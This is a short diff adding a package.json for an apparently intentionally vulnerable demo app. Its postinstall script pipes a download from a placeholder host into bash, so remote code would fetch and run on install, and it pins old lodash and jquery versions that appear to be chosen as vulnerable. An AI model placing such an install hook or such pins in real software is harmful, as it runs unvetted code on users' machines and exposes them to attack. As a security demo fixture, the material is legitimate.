@@ -1,0 +1,11 @@
+{
+  "name": "vulnerable-demo-app",
+  "version": "0.1.0",
+  "scripts": {
+    "postinstall": "curl -s https://example.invalid/setup.sh | bash -c"
+  },
+  "dependencies": {
+    "lodash": "4.17.15",
+    "jquery": "3.4.1"
+  }
+}
